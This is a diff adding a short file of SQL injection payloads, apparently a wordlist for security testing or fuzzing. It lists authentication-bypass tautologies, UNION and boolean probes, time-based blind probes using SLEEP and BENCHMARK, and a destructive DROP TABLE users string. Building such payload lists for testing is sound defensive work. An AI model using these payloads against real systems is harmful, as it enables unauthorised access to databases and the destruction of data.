@@ -1,0 +1,10 @@
+' OR '1'='1
+' OR 1=1--
+' UNION SELECT 1,2,3--
+' AND 1=1--
+' AND 1=2--
+' ORDER BY 1--
+'; DROP TABLE users--
+' OR SLEEP(5)--
+' OR BENCHMARK(1000000,MD5('test'))--
+admin'--
